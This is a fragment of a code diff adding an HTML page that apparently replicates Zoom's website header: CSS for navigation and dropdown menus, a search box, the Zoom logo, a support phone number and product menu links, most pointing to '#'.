+        border-bottom-left-radius: 20px;
+        padding: 20px;
+      }
+      #products > .dropdown-menu > .navBarMenuItems > .main_col.second_column,
+      #products > .dropdown-menu > .navBarMenuItems > .main_col.third_column,
+      #products > .dropdown-menu > .navBarMenuItems > .main_col.fourth_column {
+        margin-top: 20px;
+      }
+      #btnNewResources,
+      #btnNewProducts,
+      #btnNewSolutions {
+        font-weight: 500;
+        color: #666484;
+        font-size: 16px;
+        padding: 0;
+        border: 0;
+        background: 0;
+      }
+      #header_outer .signin > .link-myaccount {
+        background-color: #0b5cff;
+        border: 1px solid #0b5cff;
+        border-radius: 20px;
+        color: white;
+        padding: 10px 20px;
+        text-align: center;
+        text-decoration: none;
+        display: inline-block;
+        font-size: 16px;
+        cursor: pointer;
+      }
+      #navbar-left .top-pricing-new,
+      #navbar-left .search-new {
+        color: #666484 !important;
+        font-size: 16px;
+        font-weight: 500;
+        padding: 0;
+        border: 0;
+        text-transform: none;
+      }
+      a#btnLogInHostMeeting:focus {
+        text-decoration: none !important;
+      }
+      #btnJoinMeeting,
+      #btnLogInHostMeeting,
+      #btnWhiteboards {
+        text-transform: none !important;
+        color: #666484 !important;
+        font-size: 16px !important;
+      }
+      .mobile-newnav-dropdown-divider {
+        height: 1px;
+        color: #e4f0ff;
+        display: none;
+      }
+      @media screen and (min-width: 768px) {
+        .dropdown-menu.top-nav-menu-items:hover {
+          display: block;
+        }
+      }
+      .navbar-nav > li > .dropdown-menu {
+        border-radius: 20px;
+        padding-bottom: 0;
+      }
+      .navbar-nav > li.dropdown .dropdown-menu:before {
+        content: "";
+        border-right: 7px solid transparent;
+        border-bottom: 7px solid #f6f7f9;
+        border-left: 7px solid transparent;
+        position: absolute;
+        bottom: 9px;
+        left: 0;
+        right: calc(20% - 10px);
+        margin: 0 auto;
+        width: 0;
+        visibility: hidden;
+      }
+      .navbar-nav > li.dropdown .dropdown-menu:after {
+        content: "";
+        border-right: 6px solid transparent;
+        border-bottom: 15px solid #f6f7f9;
+        border-left: 6px solid transparent;
+        position: absolute;
+        bottom: 2px;
+        left: 0;
+        right: calc(20% - 10px);
+        margin: 0 auto;
+        width: 0;
+        z-index: 9999;
+        visibility: hidden;
+      }
+      .navBarMenuItems {
+        display: flex;
+        flex-wrap: wrap;
+        padding-left: 30px;
+        padding-right: 30px;
+        padding-top: 30px;
+        line-height: 1em;
+      }
+      .navBarMenuItems > .main_col {
+        flex: 1;
+        margin-right: 20px;
+      }
+      .mainSection {
+        border-bottom: 1px solid #e1e1e6;
+        margin-bottom: 20px;
+        margin-right: 20px;
+        min-height: 140px;
+      }
+      span.columnTitle {
+        font-weight: 600;
+        font-size: 20px;
+        line-height: 120%;
+        color: #00031f;
+        display: block;
+      }
+      .resourceDescription {
+        font-weight: 400;
+        font-size: 14px;
+        margin: 5px 0;
+        color: black;
+      }
+      .resourceSectionLinks {
+        display: flex;
+        flex-direction: column;
+        line-height: 1;
+        padding: 0 !important;
+      }
+      .articleSection {
+        display: flex;
+        line-height: 1;
+        padding: 20px;
+        margin-top: 30px;
+        border-bottom-right-radius: 20px;
+        border-bottom-left-radius: 20px;
+        margin-right: -30px;
+        margin-left: -30px;
+        width: 1400px;
+        background-color: #f6f7f9;
+        border-top: 1px solid #e4f0ff;
+      }
+      .articleSectionMobile {
+        display: none;
+        width: 100%;
+        line-height: 1;
+        padding-top: 10px;
+        margin-bottom: 20px;
+      }
+      .articleSubSectionNew {
+        width: 50%;
+        display: flex;
+        align-items: center;
+      }
+      .articleSubSectionNew ul {
+        padding: 0 !important;
+      }
+      .articleSubSectionNew img {
+        margin-right: 20px;
+      }
+      .articleSubSectionNew h3 {
+        font-weight: bold;
+        font-size: 20px;
+        line-height: 24px;
+        color: #232333;
+        margin: 0 0 10px 0;
+      }
+      .articleSubSectionNew p {
+        font-weight: 400;
+        font-size: 14px;
+        line-height: 17px;
+        margin: -5px 0 10px 0;
+        color: black;
+      }
+      .articleSubSectionNew a {
+        color: #0b5cff !important;
+        text-decoration: none !important;
+        font-size: 15px;
+        line-height: 24px;
+        padding: 0 !important;
+        margin-top: -5px;
+        text-transform: none;
+      }
+      .articleSubSectionNew .desktopView {
+        display: block;
+      }
+      .articleSubSectionNew .mobileAndTabView {
+        display: none;
+      }
+      @media screen and (max-width: 767px) {
+        #navbar > #navbar-left .arrow {
+          position: relative;
+        }
+        #header_outer .navbar-nav li > button {
+          text-align: left;
+          width: 95%;
+        }
+        #navbar > ul.nav.navbar-nav.navbar-right {
+          height: auto;
+          position: absolute;
+          bottom: 10px;
+          width: 100%;
+        }
+        #header_container
+          #navbar
+          ul.nav.navbar-nav.visible-xs.mobile-newmenu-items {
+          margin-top: 0;
+        }
+        #navbar > #navbar-left .arrow {
+          float: right;
+        }
+        #navbar-left .top-pricing-new {
+          margin-top: 10px;
+        }
+        .showContent {
+          display: block !important;
+        }
+        #header_outer .navbar-nav > li > a:hover {
+          background: 0;
+        }
+        .navbar-collapse {
+          background: white !important;
+          max-height: 1000px !important;
+        }
+        .mobile-newmenu-items {
+          margin-top: 0;
+        }
+        .navbar-nav > li > a {
+          color: #666484 !important;
+          font-weight: 100;
+        }
+        .mobile-newmenu-items > li > a {
+          line-height: 1em !important;
+          font-size: 16px;
+        }
+        .mobile-newmenu-items > li > a > span {
+          display: none;
+        }
+        #navbar-left {
+          display: block !important;
+          overflow: scroll;
+          height: calc(var(--vh, 1vh) * 100 - 250px) !important;
+          scrollbar-width: none;
+        }
+        .mainSection {
+          border-bottom: 0;
+          min-height: 0;
+        }
+        .mobile-newnav-dropdown-divider {
+          display: block;
+          width: auto;
+        }
+        .resourceDescription,
+        .solutionsDescription,
+        .solutionsLinkDesc,
+        .productsLinkDesc,
+        #discoverZoom {
+          display: none;
+        }
+        .productsDescription {
+          line-height: 15px;
+          margin: 10px 0 10px 0;
+        }
+        #exploreZoomOne {
+          font-weight: 600;
+          border-bottom: 0;
+          font-size: 14px;
+        }
+        .productSectionLinks li a,
+        .solutionSectionLinks li a,
+        .resourceSectionLinks li a {
+          line-height: 35px;
+        }
+        .navbar-nav > li > .dropdown-menu {
+          border-radius: 0;
+          padding-bottom: 25px;
+        }
+        .nav-dropdown-menu-contents {
+          margin-left: 50px;
+        }
+        .dropdown-menu .navBarMenuItems {
+          flex-direction: column;
+          padding-top: 15px;
+          margin-left: -60px;
+        }
+        .dropdown-menu .articleSectionMobile {
+          flex-direction: column;
+          display: block;
+          width: auto;
+          height: 130px;
+          border-radius: 10px;
+          margin-left: 40px;
+          background-color: #f6f7f9;
+        }
+        .dropdown-menu .articleSection,
+        .articleSubSectionNew p,
+        .articleSubSectionNew .desktopView {
+          display: none;
+        }
+        .articleSubSectionNew .mobileAndTabView {
+          display: block;
+          text-transform: none;
+        }
+        .dropdown-menu .resourceSectionLinks,
+        .dropdown-menu .solutionSectionLinks {
+          flex-direction: column;
+          margin-left: 10px !important;
+        }
+        .dropdown-menu .resourceDescription {
+          padding-left: 60px;
+          width: 80vw;
+        }
+        .dropdown-menu .resourceDescription,
+        .dropdown-menu .articleSubSectionNew p {
+          text-transform: initial;
+        }
+        .dropdown-menu .navBarMenuItems {
+          background: #fff;
+        }
+        .dropdown-menu .articleSubSectionNew img {
+          width: 50px;
+          height: 50px;
+          object-fit: cover;
+        }
+        .dropdown-menu .articleSubSectionNew {
+          width: 80vw;
+          margin-bottom: 10px;
+          margin-left: 10px;
+        }
+        .navBarMenuItems > .main_col {
+          width: 60vw;
+          margin-left: 50px;
+        }
+        .productsDescription {
+          font-size: 14px;
+          display: none;
+        }
+        #products > .dropdown-menu > .navBarMenuItems > .main_col {
+          width: 90vw;
+          margin-left: 40px;
+          padding-left: 10px;
+        }
+        #products > .dropdown-menu > .navBarMenuItems {
+          padding: 10px 10px 0 20px;
+          width: 10px;
+        }
+        #products > .dropdown-menu > .navBarMenuItems > .main_col.first_column {
+          margin-left: 40px;
+          border-top-right-radius: 20px;
+          border-bottom-right-radius: 20px;
+          padding: 10px;
+        }
+        .navbar-nav > li.dropdown .dropdown-menu:before {
+          border-right: 7px solid transparent;
+          border-bottom: 7px solid #eee;
+          border-left: 7px solid transparent;
+          border-bottom-color: rgba(0, 0, 0, 0);
+          position: absolute;
+          bottom: 9px;
+          left: 0;
+          right: calc(20% - 10px);
+          margin: 0 auto;
+          width: 0;
+          visibility: hidden;
+        }
+        .navbar-nav > li.dropdown .dropdown-menu:after {
+          border-right: 7px solid transparent;
+          border-bottom: 7px solid #eee;
+          border-left: 7px solid transparent;
+          border-bottom-color: rgba(0, 0, 0, 0);
+          position: absolute;
+          left: 0;
+          right: calc(20% - 10px);
+          margin: 0 auto;
+          visibility: hidden;
+        }
+        .articleSubSectionNew {
+          align-items: center;
+        }
+        #products > .dropdown-menu > .navBarMenuItems > .main_col.second_column,
+        #products > .dropdown-menu > .navBarMenuItems > .main_col.third_column,
+        #products
+          > .dropdown-menu
+          > .navBarMenuItems
+          > .main_col.fourth_column {
+          margin-top: 15px;
+        }
+        #products .first_column .mainSection {
+          border-bottom: none !important;
+        }
+      }
+      @media screen and (min-width: 1025px) {
+        #navbar-left {
+          display: flex;
+          align-items: center;
+        }
+      }
+      #black-topbar.new-black-topbar ul > li > a {
+        text-transform: none;
+        font-size: 14px;
+      }
+      #black-topbar.new-black-topbar {
+        background-color: #00031f;
+      }
+      .arrow > img {
+        transition: all 0.25s;
+        transform: rotate(0deg);
+      }
+      .arrow {
+        transition: all 0.25s;
+      }
+      .whiteBarArrow.arrow {
+        left: 0;
+        visibility: hidden;
+        opacity: 0;
+      }
+      #navbar-left::-webkit-scrollbar {
+        width: 0;
+        height: 0;
+      }
+      @media screen and (min-width: 768px) and (max-width: 1024px) {
+        #navbar-left > li.dropdown > div.dropdown-menu {
+          position: static;
+        }
+        #navbar-left {
+          width: 100%;
+          overflow: scroll;
+          height: calc(100vh - 450px) !important;
+          -webkit-overflow-scrolling: touch;
+        }
+        .searchBoxContainer {
+          display: none !important;
+        }
+        #tabletToggle {
+          display: block;
+        }
+        .whiteBarArrow.arrow {
+          position: absolute;
+          visibility: visible;
+          opacity: 1;
+          left: 95%;
+        }
+        #navbar-left > li {
+          float: none;
+        }
+        #navbar-left > li > a {
+          display: inline-block;
+          width: 100%;
+        }
+        .navBarMenuItems > .main_col:nth-child(even) {
+          margin-right: 10px;
+        }
+        #products > .dropdown-menu {
+          padding-left: 20px;
+        }
+        .mainSection {
+          min-height: 130px;
+        }
+        .productsLinkDesc,
+        .solutionsLinkDesc {
+          display: none;
+        }
+        #products > .dropdown-menu > .navBarMenuItems > .main_col.first_column {
+          padding: 10px;
+          border-top-right-radius: 20px;
+          border-bottom-right-radius: 20px;
+        }
+        #products > .dropdown-menu > .navBarMenuItems > .main_col.second_column,
+        #products > .dropdown-menu > .navBarMenuItems > .main_col.third_column,
+        #products
+          > .dropdown-menu
+          > .navBarMenuItems
+          > .main_col.fourth_column {
+          margin-top: 10px;
+        }
+        .nav-dropdown-menu-contents {
+          flex-wrap: wrap;
+          display: grid;
+          grid-column-gap: 20px;
+          grid-row-gap: 30px;
+          grid-template-columns: repeat(2, 1fr);
+        }
+        .articleSection {
+          width: -webkit-fill-available;
+          border-radius: 10px;
+          padding: 5px 10px 5px 10px;
+        }
+        .articleSubSectionNew a,
+        .articleSubSectionNew p {
+          display: none !important;
+        }
+        .articleSubSectionNew img {
+          width: 60px;
+          height: 60px;
+        }
+        .articleSubSectionNew .desktopView {
+          display: none;
+        }
+        .articleSubSectionNew .mobileAndTabView {
+          display: block !important;
+          text-transform: none;
+        }
+        #navbar-left > #resources > .dropdown-menu {
+          padding-bottom: 0;
+        }
+        #navbar-left > #products > .dropdown-menu {
+          padding-bottom: 20px;
+        }
+        #navbar-left > #solutions > .dropdown-menu {
+          padding-bottom: 20px;
+        }
+        .productSectionLinks,
+        .solutionSectionLinks,
+        .resourceSectionLinks {
+          line-height: 2;
+        }
+      }
+      @media screen and (max-width: 768px) {
+        .whiteBarArrow.arrow {
+          visibility: visible;
+          opacity: 1;
+        }
+      }
+      #navbar ul#mobileButtons {
+        display: flex !important;
+        align-content: space-between;
+        box-shadow: 0 0 1px rgb(0 0 0 / 60%);
+        padding-top: 10px;
+        padding-bottom: 10px;
+        margin-top: 10px;
+      }
+      li.signin:empty {
+        display: none;
+      }
+      #header nav.container button.navbar-toggle.collapsed > span {
+        transform: rotate(0deg) !important;
+        top: 0 !important;
+        right: 0 !important;
+        width: 22px !important;
+        opacity: 100% !important;
+        transition: 0.25s ease-in-out !important;
+      }
+      #header nav.container button.navbar-toggle > span:nth-child(2) {
+        position: relative;
+        transform: rotate(-45deg);
+        transform-origin: right center;
+        top: -4px;
+        transition: 0.25s ease-in-out !important;
+      }
+      .navbar-default #tabletToggle.navbar-toggle:hover,
+      .navbar-default #tabletToggle.navbar-toggle:focus {
+        background-color: white;
+      }
+      #header nav.container button.navbar-toggle > span:nth-child(3) {
+        width: 0;
+        opacity: 0;
+        transition: 0.25s ease-in-out !important;
+      }
+      #header nav.container button.navbar-toggle > span:nth-child(4) {
+        position: relative;
+        transform-origin: right center;
+        transform: rotate(45deg);
+        top: 0;
+        transition: 0.25s ease-in-out !important;
+      }
+      #header_container
+        #navbar
+        ul.nav.navbar-nav.visible-xs.mobile-newmenu-items
+        > li {
+        text-transform: none;
+      }
+      @media screen and (min-width: 1025px) {
+        #searchWrapperWhiteBar {
+          display: none !important;
+        }
+        #products > .dropdown-menu {
+          left: -150px;
+          padding-top: 0;
+        }
+        #solutions > .dropdown-menu {
+          left: -260px;
+        }
+        #solutions > .dropdown-menu > .navBarMenuItems {
+          padding: 20px 20px 20px 20px;
+        }
+        #resources > .dropdown-menu > .navBarMenuItems {
+          padding: 20px 20px 0 20px;
+        }
+        .articleSection {
+          margin-left: -20px;
+        }
+        span.columnTitle,
+        .articleSubSectionNew h3 {
+          font-size: 16px;
+        }
+        .productSectionLinks li a,
+        .solutionSectionLinks li a,
+        .resourceSectionLinks li a {
+          font-size: 14px !important;
+        }
+        .productsLinkDesc,
+        .solutionsLinkDesc {
+          font-size: 12px;
+        }
+        .articleSubSectionNew a {
+          font-size: 14px;
+        }
+        .articleSubSectionNew img {
+          height: 75px;
+          width: 75px;
+        }
+        .topnav-product-icon {
+          width: 28px !important;
+          height: 28px !important;
+        }
+        #resources > .dropdown-menu {
+          left: -380px;
+        }
+        .nav-dropdown-menu-contents {
+          display: flex;
+          flex-direction: row;
+        }
+      }
+      @media (min-width: 1440px) {
+        #resources > .dropdown-menu,
+        #solutions > .dropdown-menu,
+        #products > .dropdown-menu {
+          width: 1400px !important;
+        }
+      }
+      @media (min-width: 1240px) {
+        #resources > .dropdown-menu,
+        #solutions > .dropdown-menu,
+        #products > .dropdown-menu {
+          width: 1200px;
+        }
+      }
+      @media screen and (min-width: 1130px) and (max-width: 1239px) {
+        #resources > .dropdown-menu,
+        #solutions > .dropdown-menu,
+        #products > .dropdown-menu {
+          width: 1100px;
+        }
+      }
+      @media screen and (min-width: 1025px) and (max-width: 1129px) {
+        #resources > .dropdown-menu {
+          width: 1000px;
+          left: -370px;
+        }
+        #solutions > .dropdown-menu,
+        #products > .dropdown-menu {
+          width: 1000px;
+        }
+      }
+      .topnav-product-icon {
+        height: 35px;
+        width: 35px;
+        flex-shrink: 0;
+        object-fit: none;
+        margin-right: 10px;
+      }
+      @media screen and (max-width: 1024px) {
+        #navbar-left > li {
+          border-bottom: 1px solid #e1e1e6;
+        }
+        .dropdown-menu .columnTitle {
+          font-size: 16px;
+          text-transform: none;
+        }
+      }
+      #navbar-left .top-pricing-new:hover {
+        color: #0e72ed !important;
+        text-decoration: none;
+      }
+      #navbar-left .search-new:hover {
+        text-decoration: none;
+      }
+      #navbar-left > li {
+        margin: 0 15px;
+      }
+      #navbar-left > li:nth-child(5) {
+        border-bottom: none !important;
+      }
+      #navbar-left > li > button:hover,
+      #navbar-left > li > a:hover {
+        color: #0e72ed;
+      }
+      #products .first_column .mainSection {
+        border-bottom: 1px solid #666484;
+      }
+      ul.list-inline.pull-right.visible-xs > li > a {
+        font-size: 16px;
+        text-decoration: none;
+      }
+      @media screen and (min-width: 1025px) and (max-width: 1150px) {
+        html:lang(en-US) .loggedin #btnNewResources,
+        html:lang(en-US) .loggedin #btnNewProducts,
+        html:lang(en-US) .loggedin #btnNewSolutions,
+        html:lang(en-US) .loggedin .top-pricing-new,
+        html:lang(en-US) .loggedin #btnJoinMeeting,
+        html:lang(en-US) .loggedin #btnLogInHostMeeting,
+        html:lang(en-US) .loggedin #btnWhiteboards,
+        html:lang(en-US) .loggedin .link-myaccount {
+          font-size: 14px !important;
+        }
+      }
+      .searchButton {
+        display: flex;
+        flex-direction: row;
+        font-size: 14px;
+        color: #fff;
+        font-weight: 300;
+        text-decoration: none;
+        cursor: pointer;
+        align-items: center;
+      }
+      .searchButton .searchButtonIcon {
+        width: 25px;
+        height: 30px;
+        padding-right: 5px;
+      }
+      #searchWrapperWhiteBar {
+        margin: 0 15px;
+        border-bottom: 1px solid #e1e1e6;
+        display: flex;
+        flex-direction: row;
+        cursor: pointer;
+      }
+      #searchBox {
+        flex-direction: row;
+        background-color: white;
+        border-radius: 5px;
+        justify-content: center;
+        width: 300px;
+        display: none;
+      }
+      .searchIcon,
+      .cancelSearchIcon {
+        width: 30px;
+        height: 30px;
+        color: #747487;
+        cursor: pointer;
+      }
+      .searchIcon {
+        padding-left: 12px;
+      }
+      div#searchBox input[type="text"] {
+        font-size: 14px;
+        background: white;
+        width: 80%;
+        height: 30px;
+        border: 0;
+        padding-left: 10px;
+        font-weight: 400;
+        color: #67768b;
+      }
+      .bi.bi-search {
+        color: #747487;
+      }
+      .bi.bi-x {
+        border-top-right-radius: 5px;
+        border-bottom-right-radius: 5px;
+        background-color: white;
+      }
+      #searchWrapperWhiteBar .searchButtonIcon {
+        margin: 2px;
+      }
+      .searchBoxContainer {
+        display: flex;
+        flex-direction: row;
+      }
+      div#searchBox input:focus {
+        outline: 0;
+      }
+      #black-topbar ul {
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+      ul.productSectionLinks img.virtual-meetings {
+        object-position: -27px -37px;
+      }
+      ul.productSectionLinks img.team-chat {
+        object-position: -27px -110px;
+      }
+      ul.productSectionLinks img.voip-phone-system {
+        object-position: -27px -181px;
+      }
+      ul.productSectionLinks img.online-whiteboard {
+        object-position: -27px -253px;
+      }
+      ul.productSectionLinks img.conversation-intelligence {
+        object-position: -99px -253px;
+      }
+      ul.productSectionLinks img.email-calendar {
+        object-position: -27px -325px;
+      }
+      ul.productSectionLinks img.conference-room-system {
+        object-position: -99px -37px;
+      }
+      ul.productSectionLinks img.connected-conference-room {
+        object-position: -99px -109px;
+      }
+      ul.productSectionLinks img.workplaces {
+        object-position: -99px -181px;
+      }
+      ul.productSectionLinks img.event-platform {
+        object-position: -171px -37px;
+      }
+      ul.productSectionLinks img.single-session-events {
+        object-position: -171px -109px;
+      }
+      ul.productSectionLinks img.online-webinars {
+        object-position: -171px -181px;
+      }
+      ul.productSectionLinks img.community-events {
+        object-position: -171px -253px;
+      }
+      ul.productSectionLinks img.cloud-contract-center {
+        object-position: -243px -37px;
+      }
+      ul.productSectionLinks img.virtual-agent {
+        object-position: -243px -109px;
+      }
+    </style>
+  </head>
+  <body>
+
+
+   
+
+    <!-- the second page starting point -->
+
+    <div style="" id="next">
+      <div id="header_container" class="loggedin zoom-newhd">
+        <div id="header_outer" class="container clearfix home zoom-newhd">
+          <div id="header" class="navbar navbar-default navbar-fixed-top">
+            <nav
+              id="black-topbar"
+              class="new-black-topbar hidden-xs noanimate"
+              role="navigation"
+              aria-label="Resources"
+            >
+              <div class="container">
+                <ul class="list-inline pull-right" role="menubar">
+                  <li role="button">
+                    <div class="searchBoxContainer">
+                      <div
+                        class="searchButton"
+                        aria-expanded="false"
+                        aria-controls="searchBox"
+                        tabindex="0"
+                      >
+                        <span class="searchButtonIcon"
+                          ><svg
+                            xmlns="http://www.w3.org/2000/svg"
+                            focusable="false"
+                            enable-background="new 0 0 20 20"
+                            viewBox="0 0 20 20"
+                            role="img"
+                          >
+                            <g fill="currentColor">
+                              <path
+                                d="m8.368 16.736c-4.614 0-8.368-3.754-8.368-8.368s3.754-8.368 8.368-8.368 8.368 3.754 8.368 8.368-3.754 8.368-8.368 8.368m0-14.161c-3.195 0-5.793 2.599-5.793 5.793s2.599 5.793 5.793 5.793 5.793-2.599 5.793-5.793-2.599-5.793-5.793-5.793"
+                              ></path>
+                              <path
+                                d="m18.713 20c-.329 0-.659-.126-.91-.377l-4.552-4.551c-.503-.503-.503-1.318 0-1.82.503-.503 1.318-.503 1.82 0l4.552 4.551c.503.503.503 1.318 0 1.82-.252.251-.581.377-.91.377"
+                              ></path>
+                            </g></svg
+                        ></span>
+                        <div id="searchText">Search</div>
+                      </div>
+                      <div id="searchBox">
+                        <span
+                          class="searchIcon"
+                          aria-label="Search"
+                          tabindex="-1"
+                          ><svg
+                            xmlns="#"
+                            width="16"
+                            height="16"
+                            fill="currentColor"
+                            class="bi bi-search"
+                            viewBox="0 0 16 16"
+                          >
+                            <path
+                              d="M11.742 10.344a6.5 6.5 0 1 0-1.397 1.398h-.001c.03.04.062.078.098.115l3.85 3.85a1 1 0 0 0 1.415-1.414l-3.85-3.85a1.007 1.007 0 0 0-.115-.1zM12 6.5a5.5 5.5 0 1 1-11 0 5.5 5.5 0 0 1 11 0z"
+                            ></path></svg></span
+                        ><input
+                          id="searchInput"
+                          type="text"
+                          role="searchbox"
+                          aria-label="Search"
+                          placeholder="Enter search here..."
+                          data-url="#"
+                        /><span
+                          class="cancelSearchIcon"
+                          aria-label="Cancel Search"
+                          tabindex="-1"
+                          ><svg
+                            xmlns="#"
+                            width="30"
+                            height="30"
+                            fill="currentColor"
+                            class="bi bi-x"
+                            viewBox="0 0 16 16"
+                            style="margin: 0px"
+                          >
+                            <path
+                              d="M4.646 4.646a.5.5 0 0 1 .708 0L8 7.293l2.646-2.647a.5.5 0 0 1 .708.708L8.707 8l2.647 2.646a.5.5 0 0 1-.708.708L8 8.707l-2.646 2.647a.5.5 0 0 1-.708-.708L7.293 8 4.646 5.354a.5.5 0 0 1 0-.708z"
+                            ></path></svg
+                        ></span>
+                      </div>
+                    </div>
+                  </li>
+                  <li role="link">
+                    <a
+                      role="menuitem"
+                      href="#"
+                      target="_blank"
+                      tracking-id="headerSupport"
+                      tracking-category="NavHeader"
+                      >Support</a
+                    >
+                  </li>
+                  <li role="button">
+                    <a
+                      role="menuitem"
+                      href="tel:1.888.799.9666"
+                      aria-label="Call 1.888.799.9666"
+                      class="support-phone"
+                      >1.888.799.9666</a
+                    >
+                  </li>
+                  <li role="none">
+                    <span
+                      style="border-left: 1px solid rgba(255, 255, 255, 0.25)"
+                    ></span>
+                  </li>
+                  <li role="link">
+                    <a
+                      role="menuitem"
+                      href="#"
+                      tracking-id="headerDemo"
+                      tracking-category="NavHeader"
+                      >Request a Demo</a
+                    >
+                  </li>
+                </ul>
+              </div>
+            </nav>
+            <nav class="container" role="banner">
+              <div class="navbar-header">
+                <button
+                  aria-controls="navbar"
+                  aria-expanded="false"
+                  data-target="#navbar"
+                  data-toggle="collapse"
+                  class="navbar-toggle collapsed"
+                  type="button"
+                  value="navbar"
+                >
+                  <span class="sr-only">Toggle navigation</span
+                  ><span class="icon-bar"></span><span class="icon-bar"></span
+                  ><span class="icon-bar"></span>
+                </button>
+                <ul
+                  class="list-inline pull-right visible-xs"
+                  style="line-height: 50px"
+                >
+                  <li style="padding-right: 15px">
+                    <a href="#" target="_blank">Join</a>
+                  </li>
+                  <li style="padding-right: 15px">
+                    <a id="mobile-host-btn" href="#" target="_blank">Host</a>
+                  </li>
+                </ul>
+                <div class="left">
+                  <a class="imglink" href="#" aria-label="Zoom Home Page"
+                    ><img
+                      class="logo"
+                      src="https://st2.zoom.us/static/6.3.24732/image/new/topNav/Zoom_logo.svg"
+                      alt="Zoom Logo"
+                  /></a>
+                </div>
+              </div>
+              <div>
+                <div class="navbar-collapse collapse" id="navbar">
+                  <button
+                    id="tabletToggle"
+                    aria-controls="navbar-left"
+                    aria-expanded="false"
+                    data-target="#navbar-left"
+                    data-toggle="collapse"
+                    class="navbar-toggle collapsed hidden-xs"
+                    type="button"
+                    value="navbar"
+                  >
+                    <span class="sr-only">Toggle navigation</span
+                    ><span class="icon-bar"></span><span class="icon-bar"></span
+                    ><span class="icon-bar"></span>
+                  </button>
+                  <ul
+                    id="navbar-left"
+                    class="nav navbar-nav collapse"
+                    role="navigation"
+                    aria-label="product information"
+                  >
+                    <div id="searchWrapperWhiteBar">
+                      <span class="searchButtonIcon"
+                        ><a class="search-new" href="#"
+                          ><svg
+                            xmlns="http://www.w3.org/2000/svg"
+                            width="16"
+                            height="16"
+                            fill="currentColor"
+                            class="bi bi-search"
+                            viewBox="0 0 16 16"
+                          >
+                            <path
+                              d="M11.742 10.344a6.5 6.5 0 1 0-1.397 1.398h-.001c.03.04.062.078.098.115l3.85 3.85a1 1 0 0 0 1.415-1.414l-3.85-3.85a1.007 1.007 0 0 0-.115-.1zM12 6.5a5.5 5.5 0 1 1-11 0 5.5 5.5 0 0 1 11 0z"
+                            ></path></svg></a
+                      ></span>
+                      <li role="link">
+                        <a class="search-new" href="#">Search</a>
+                      </li>
+                    </div>
+                    <li
+                      role="menuitem"
+                      class="dropdown new-products"
+                      id="products"
+                      aria-haspopup="true"
+                    >
+                      <button
+                        id="btnNewProducts"
+                        data-toggle="dropdown"
+                        aria-expanded="false"
+                        class="highLight"
+                      >
+                        Products<span class="whiteBarArrow arrow"
+                          ><img alt="" src="#"
+                        /></span>
+                      </button>
+                      <div
+                        class="dropdown-menu top-nav-menu-items"
+                        role="menubar"
+                      >
+                        <div class="navBarMenuItems nav-dropdown-menu-contents">
+                          <div class="main_col first_column">
+                            <div class="mainSection">
+                              <span class="columnTitle font-happy"
+                                >Zoom One</span
+                              >
+                              <p class="productsDescription showContent">
+                                Everything you need to work together, all in one
+                                place.
+                              </p>
+                              <p>
+                                <a href="#" id="exploreZoomOne"
+                                  >Explore Zoom One’s Collaboration Tools</a
+                                >
+                              </p>
+                            </div>
+                            <ul class="productSectionLinks">
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon virtual-meetings"
+                                  src="#"
+                                  alt="Virtual Meetings"
+                                />
+                                <div>
+                                  <a role="menuitem" href="#"
+                                    >Virtual Meetings</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Connect virtually from anywhere with Zoom
+                                    Meetings
+                                  </p>
+                                </div>
+                              </li>
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon team-chat"
+                                  src="#"
+                                  alt="Team Chat"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Team Chat</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Collaborate together with Zoom Team Chat
+                                  </p>
+                                </div>
+                              </li>
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon voip-phone-system"
+                                  src="#"
+                                  alt="VoIP Phone System"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >VoIP Phone System</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Call the world with Zoom Phone
+                                  </p>
+                                </div>
+                              </li>
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon online-whiteboard"
+                                  src="#"
+                                  alt="Online Whiteboard"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Online Whiteboard</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Create and brainstorm with Zoom Whiteboard
+                                  </p>
+                                </div>
+                              </li>
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon conversation-intelligence"
+                                  src="#"
+                                  alt="Conversation Intelligence"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Conversation Intelligence</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Rich conversation analytics to improve sales
+                                  </p>
+                                </div>
+                              </li>
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon email-calendar"
+                                  src="#"
+                                  alt="email-calendar"
+                                />
+                                <div>
+                                  <a role="menuitem" href="#"
+                                    >Email and Calendar</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Send and receive messages and calendar
+                                    invitations
+                                  </p>
+                                </div>
+                              </li>
+                            </ul>
+                          </div>
+                          <div class="main_col second_column">
+                            <div class="mainSection">
+                              <span class="columnTitle font-happy"
+                                >Zoom Spaces</span
+                              >
+                              <p class="productsDescription">
+                                Innovative video solutions for every meeting
+                                space.
+                              </p>
+                            </div>
+                            <ul class="productSectionLinks">
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon conference-room-system"
+                                  src="#"
+                                  alt="Conference Room Systems"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Conference Room Systems</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Bring meeting spaces online with Zoom Rooms
+                                  </p>
+                                </div>
+                              </li>
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon connected-conference-room"
+                                  src="#"
+                                  alt="Connected Conference Rooms"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
